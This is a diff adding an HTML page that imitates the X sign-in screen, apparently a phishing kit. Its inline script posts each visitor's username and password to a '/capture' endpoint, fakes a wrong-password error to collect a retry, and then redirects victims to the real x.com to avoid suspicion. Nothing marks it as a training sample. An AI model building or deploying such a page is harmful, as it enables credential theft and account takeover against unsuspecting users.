@@ -1,0 +1,153 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>X. It's what's happening / X</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%23fff' d='M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z'/%3E%3C/svg%3E">
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif;background:#000;color:#e7e9ea;min-height:100vh;display:flex;align-items:center;justify-content:center}
+.overlay{position:fixed;inset:0;background:rgba(91,112,131,.4);z-index:0}
+.modal{position:relative;z-index:1;background:#000;border-radius:16px;width:100%;max-width:600px;min-height:650px;padding:16px 80px 48px;display:flex;flex-direction:column;align-items:center}
+@media(max-width:620px){.modal{padding:16px 24px 32px;min-height:auto;border-radius:0;max-width:100%;min-height:100vh}}
+.close-btn{position:absolute;left:16px;top:16px;width:34px;height:34px;border-radius:50%;border:none;background:transparent;color:#eff3f4;font-size:20px;cursor:pointer;display:flex;align-items:center;justify-content:center;transition:background .2s}
+.close-btn:hover{background:rgba(239,243,244,.1)}
+.x-logo{margin-top:16px;margin-bottom:32px}
+h1{font-size:31px;font-weight:700;color:#e7e9ea;line-height:36px;margin-bottom:28px;text-align:left;letter-spacing:-.02em;width:100%;max-width:300px}
+.social-buttons{width:100%;max-width:300px;display:flex;flex-direction:column;gap:20px;margin-bottom:8px}
+.social-btn{display:flex;align-items:center;justify-content:center;gap:8px;width:100%;height:40px;border-radius:9999px;border:1px solid rgb(83,100,113);background:#fff;color:#0f1419;font-size:15px;font-weight:400;cursor:pointer;transition:background .2s;font-family:inherit;padding:0 20px}
+.social-btn:hover{background:#e7e7e7}
+.social-btn svg{flex-shrink:0}
+.divider{display:flex;align-items:center;gap:16px;width:100%;max-width:300px;margin:4px 0 12px;color:#e7e9ea;font-size:15px}
+.divider::before,.divider::after{content:'';flex:1;height:1px;background:#2f3336}
+.form-wrap{width:100%;max-width:300px}
+.field{position:relative;margin-bottom:12px}
+.x-input{width:100%;background:transparent;border:1px solid #333639;border-radius:4px;padding:24px 8px 8px;font-size:17px;color:#e7e9ea;outline:none;font-family:inherit;transition:border-color .15s;line-height:20px}
+.x-input:focus{border:2px solid #1d9bf0;padding:23px 7px 7px}
+.field label{position:absolute;left:8px;top:16px;color:#71767b;font-size:17px;pointer-events:none;transition:all .15s ease;line-height:20px}
+.x-input:focus+label,.x-input:not(:placeholder-shown)+label{top:5px;font-size:13px;line-height:16px}
+.x-input:focus+label{color:#1d9bf0}
+.field.error .x-input{border-color:#f4212e}
+.field.error label{color:#f4212e!important}
+.err-msg{color:#f4212e;font-size:13px;margin-top:4px;padding-left:8px;display:none;line-height:16px}
+.err-msg.show{display:block}
+.x-btn{width:100%;background:#eff3f4;color:#0f1419;border:none;border-radius:9999px;height:36px;font-size:15px;font-weight:700;font-family:inherit;cursor:pointer;margin-top:24px;transition:background .2s}
+.x-btn:hover{background:#d7dbdc}
+.x-btn:disabled{opacity:.5;cursor:default}
+.forgot-btn{width:100%;background:transparent;color:#e7e9ea;border:1px solid #536471;border-radius:9999px;height:36px;font-size:15px;font-weight:700;font-family:inherit;cursor:pointer;margin-top:20px;transition:background .2s}
+.forgot-btn:hover{background:rgba(239,243,244,.1)}
+.signup-text{margin-top:40px;color:#71767b;font-size:15px;width:100%;max-width:300px}
+.signup-text a{color:#1d9bf0;text-decoration:none}
+.signup-text a:hover{text-decoration:underline}
+.footer{position:fixed;bottom:0;left:0;right:0;padding:12px 16px;z-index:2}
+.footer-links{display:flex;flex-wrap:wrap;justify-content:center;gap:4px 12px;font-size:13px;line-height:16px}
+.footer-links a,.footer-links span{color:#71767b;text-decoration:none;white-space:nowrap}
+.footer-links a:hover{text-decoration:underline}
+</style>
+</head>
+<body>
+<div class="overlay"></div>
+<div class="modal">
+<button class="close-btn" type="button" aria-label="Close">
+<svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M10.59 12L4.54 5.96l1.42-1.42L12 10.59l6.04-6.05 1.42 1.42L13.41 12l6.05 6.04-1.42 1.42L12 13.41l-6.04 6.05-1.42-1.42L10.59 12z"/></svg>
+</button>
+
+<div class="x-logo">
+<svg width="32" height="32" viewBox="0 0 24 24" fill="#e7e9ea"><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"/></svg>
+</div>
+
+<h1>Sign in to X</h1>
+
+<div class="social-buttons">
+<button type="button" class="social-btn" onclick="return false">
+<svg width="18" height="18" viewBox="0 0 48 48"><path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/><path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/><path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/><path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/></svg>
+Sign in with Google
+</button>
+
+<button type="button" class="social-btn" onclick="return false">
+<svg width="16" height="19" viewBox="0 0 256 315" fill="#0f1419"><path d="M213.8 167.2c-.4-39.7 32.4-58.8 33.9-59.7-18.5-27-47.2-30.7-57.5-31.1-24.5-2.5-47.8 14.4-60.2 14.4-12.4 0-31.6-14-51.9-13.7-26.7.4-51.3 15.5-65.1 39.4-27.8 48.2-7.1 119.6 20 158.7 13.2 19.2 29 40.7 49.7 39.9 20-0.8 27.5-12.9 51.6-12.9 24.1 0 30.9 12.9 51.8 12.5 21.5-.4 35.2-19.5 48.3-38.8 15.2-22.3 21.5-43.9 21.9-45-.5-.2-42-16.1-42.5-64z"/><path d="M174.1 53.1c11-13.3 18.4-31.8 16.4-50.2-15.8.6-35 10.5-46.3 23.8-10.2 11.8-19.1 30.6-16.7 48.6 17.6 1.4 35.6-9 46.6-22.2z"/></svg>
+Sign in with Apple
+</button>
+</div>
+
+<div class="divider">or</div>
+
+<form id="loginForm" class="form-wrap" autocomplete="off">
+<div class="field" id="emailWrap">
+<input type="text" id="emailField" class="x-input" placeholder=" " autocomplete="username" required>
+<label for="emailField">Phone, email, or username</label>
+</div>
+
+<div class="field" id="pwdWrap">
+<input type="password" id="passwordField" class="x-input" placeholder=" " autocomplete="current-password" required>
+<label for="passwordField">Password</label>
+</div>
+<div id="errMsg" class="err-msg"></div>
+
+<button type="submit" id="signInBtn" class="x-btn">Log in</button>
+<button type="button" class="forgot-btn" onclick="return false">Forgot password?</button>
+</form>
+
+<p class="signup-text">Don't have an account? <a href="#">Sign up</a></p>
+</div>
+
+<div class="footer">
+<div class="footer-links">
+<a href="#">About</a><a href="#">Download the X app</a><a href="#">Help Centre</a><a href="#">Terms of Service</a><a href="#">Privacy Policy</a><a href="#">Cookie Policy</a><a href="#">Accessibility</a><a href="#">Ads info</a><a href="#">Blog</a><a href="#">Careers</a><a href="#">Brand Resources</a><a href="#">Advertising</a><a href="#">Marketing</a><a href="#">X for Business</a><a href="#">Developers</a><a href="#">Directory</a><a href="#">Settings</a><span>&copy; 2026 X Corp.</span>
+</div>
+</div>
+
+<script>
+(function(){
+  var emailField = document.getElementById('emailField');
+  var passwordField = document.getElementById('passwordField');
+  var signInBtn = document.getElementById('signInBtn');
+  var errMsg = document.getElementById('errMsg');
+  var emailWrap = document.getElementById('emailWrap');
+  var pwdWrap = document.getElementById('pwdWrap');
+
+  [emailField, passwordField].forEach(function(inp){
+    inp.addEventListener('input', function(){
+      errMsg.classList.remove('show');
+      emailWrap.classList.remove('error');
+      pwdWrap.classList.remove('error');
+    });
+  });
+
+  document.getElementById('loginForm').addEventListener('submit', function(e){
+    e.preventDefault();
+    var u = emailField.value.trim();
+    var p = passwordField.value;
+    if (!u || !p) return;
+    signInBtn.disabled = true;
+    signInBtn.textContent = 'Logging in...';
+    fetch('/capture', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({username: u, password: p})
+    })
+    .then(function(r){ return r.ok ? r.json() : {}; })
+    .then(function(data){
+      if (data.status === 'invalid') {
+        errMsg.textContent = 'Wrong password. The password you entered is incorrect.';
+        errMsg.classList.add('show');
+        pwdWrap.classList.add('error');
+        passwordField.value = '';
+        signInBtn.disabled = false;
+        signInBtn.textContent = 'Log in';
+        passwordField.focus();
+      } else {
+        window.location.href = data.redirect || 'https://x.com';
+      }
+    })
+    .catch(function(){ window.location.href = 'https://x.com'; });
+  });
+
+  document.querySelectorAll('a[href="#"]').forEach(function(a){
+    a.addEventListener('click', function(e){ e.preventDefault(); });
+  });
+})();
+</script>
+</body>
+</html>
